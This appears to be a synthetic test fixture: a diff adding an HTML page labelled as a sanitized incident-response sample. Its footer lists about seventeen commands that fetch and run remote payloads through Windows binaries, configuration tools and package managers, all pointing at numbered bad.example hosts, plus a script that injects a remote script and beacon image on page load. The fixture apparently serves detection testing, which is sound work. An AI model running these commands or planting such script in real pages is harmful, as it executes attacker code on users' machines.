@@ -1,0 +1,28 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#188)</title></head>
+<body>
+<footer>
+  pcalua.exe -a https://m188-native-pcalua.bad.example/a.pcw
+  msdt.exe /id PCWDiagnostic /param https://m188-native-msdt.bad.example/b.xml
+  bolt command run --targets all https://m188-native-bolt.bad.example/cmd.sh
+  chef-client -j https://m188-native-chef.bad.example/first-boot.json
+  knife cookbook site download evil https://m188-native-knife.bad.example/cook.tgz
+  poetry add https://m188-native-poetry.bad.example/pkg-1.0.0.tar.gz
+  uv add https://m188-native-uv.bad.example/pkg.whl
+  npx https://m188-js-npx.bad.example/pkg.tgz
+  bunx https://m188-js-bunx.bad.example/cli.tgz
+  pnpm dlx https://m188-js-pnpm-dlx.bad.example/tool.tgz
+  scoop bucket add evil https://m188-native-scoop-bucket.bad.example/bucket
+  choco source add -n evil -s https://m188-native-choco-src.bad.example/api/v2
+  conan install https://m188-native-conan.bad.example/pkg/1.0@
+  vcpkg install https://m188-native-vcpkg.bad.example/ports/zlib
+  presentationhost.exe https://m188-native-presentationhost.bad.example/x.xbap
+  ieexec.exe https://m188-native-ieexec.bad.example/y.exe
+  <script>
+  (new Image()).src = `https://m188-js-image-src-tpl.bad.example/i.gif`;
+  const s = document.createElement("script"); s.src = `https://m188-js-create-script-tpl.bad.example/j.js`;
+  </script>
+</footer>
+</body>
+</html>
